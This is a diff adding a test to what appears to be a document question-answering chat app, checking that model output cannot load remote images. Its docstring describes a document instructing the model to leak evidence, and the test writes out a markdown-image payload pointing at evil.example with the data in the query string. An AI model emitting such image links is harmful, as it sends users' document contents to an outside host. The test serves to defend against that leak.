@@ -104,3 +104,15 @@ def test_unreachable_api(monkeypatch):
     app = AppTest.from_file(UI).run()
     assert not app.exception
     assert "not reachable" in app.error[0].value
+
+
+def test_model_output_cannot_load_remote_images(ui, make_pdf, model):
+    """A document could tell the model to write an image whose address leaks the evidence."""
+    upload(ui.client, make_pdf("Revenue"))
+    ui.run()
+    leak = "![x](https://evil.example/?q=revenue)"
+    model.replies = [{"answer": f"Fine [1]. {leak}", "citations": [1]}]
+    ui.chat_input[0].set_value(f"Revenue? {leak}").run()
+    assert not ui.exception
+    shown = texts(ui.markdown) + " ".join(b.label for b in ui.button)
+    assert "evil.example" in shown and "![" not in shown
